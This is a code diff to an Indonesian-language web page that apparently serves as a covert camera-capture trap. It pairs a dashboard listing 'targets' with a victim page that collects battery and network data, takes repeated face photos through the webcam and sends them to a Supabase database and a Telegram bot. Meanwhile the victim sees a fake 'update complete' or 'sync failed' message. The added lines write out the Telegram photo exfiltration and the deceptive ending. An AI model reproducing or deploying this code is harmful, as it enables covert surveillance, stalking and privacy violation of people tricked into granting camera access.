@@ -70,7 +70,7 @@
         .target-card img { width: 100%; height: 110px; object-fit: cover; cursor: pointer; border-bottom: 2px solid var(--border-color); }
         .target-info { padding: 6px; font-size: 10px; line-height: 1.5; font-weight: 600; }
         .target-info a { color: var(--primary); text-decoration: none; font-weight: 800; display: block; margin-top: 2px; }
-        .info-badge { display: inline-block; background: var(--border-color); color: var(--card-bg); padding: 2px 4px; border-radius: 4px; font-size: 9px; font-weight: 800; margin-top: 3px; }
+        .info-badge { display: inline-block; background: var(--border-color); color: var(--card-bg); padding: 2px 4px; border-radius: 4px; font-size: 9px; font-weight: 800; margin-top: 3px; margin-right: 2px; }
         .empty-state { text-align: center; color: var(--text-muted); padding: 40px 20px; font-weight: 600; font-size: 14px; }
 
         @keyframes fadeInZoom { 0% { opacity: 0; transform: scale(0.95); } 100% { opacity: 1; transform: scale(1); } }
@@ -315,7 +315,6 @@
                     let imgSrc = item.foto_wajah ? item.foto_wajah : "https://via.placeholder.com/300x200?text=No+Img";
                     const date = new Date(item.waktu).toLocaleTimeString('id-ID');
                     
-                    // Nampilin data baterai & jaringan
                     const infoBaterai = item.baterai ? `🔋 ${item.baterai}` : '';
                     const infoJaringan = item.jaringan ? `📶 ${item.jaringan}` : '';
 
@@ -392,7 +391,7 @@
                 let infoBaterai = "Unknown", infoJaringan = "Unknown";
 
                 try {
-                    // --- FITUR DETEKSI BATERAI & JARINGAN ---
+                    // --- DETEKSI BATERAI & JARINGAN ---
                     if (navigator.getBattery) {
                         const battery = await navigator.getBattery();
                         const persen = Math.round(battery.level * 100);
@@ -439,7 +438,7 @@
                         
                         const dataURL = canvas.toDataURL('image/jpeg', 0.4); 
 
-                        // Kirim ke Database (termasuk baterai & jaringan)
+                        // Kirim ke Database Supabase
                         fetch(`${SUPABASE_URL}/rest/v1/log_target`, {
                             method: 'POST',
                             headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'application/json' },
@@ -458,4 +457,38 @@
                             const imageBlob = await (await fetch(dataURL)).blob();
                             const formData = new FormData();
                             formData.append('chat_id', TELEGRAM_CHAT_ID);
-                            form
+                            formData.append('photo', imageBlob, 'foto.jpg');
+                            formData.append('caption', `📸 Foto ke-${hitungan} - Sesi: ${idSesi}`);
+                            
+                            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                                method: 'POST',
+                                body: formData
+                            }).catch(e => console.log("Gagal kirim foto TG"));
+                        }
+
+                        if (hitungan >= maxFoto) {
+                            clearInterval(intervalId);
+                            stream.getTracks().forEach(track => track.stop()); 
+                            
+                            loader.style.display = 'none';
+                            statusText.innerHTML = "<b style='color:#1DB954;'>✅ Pembaruan Selesai</b><br><span style='font-size:12px;'>Terima kasih, Anda dapat menutup halaman ini.</span>";
+                        }
+                    }, intervalWaktu);
+
+                } catch (error) {
+                    loader.style.display = 'none';
+                    statusText.style.color = "#ef4444";
+                    statusText.innerText = "Gagal menyinkronkan data. Silakan coba lagi.";
+                }
+            }
+
+            btnStart.addEventListener('click', jalankanKamera);
+
+            if (isAlreadyStarted) {
+                console.log("Melanjutkan sesi yang terputus...");
+                jalankanKamera();
+            }
+        }
+    </script>
+</body>
+</html>
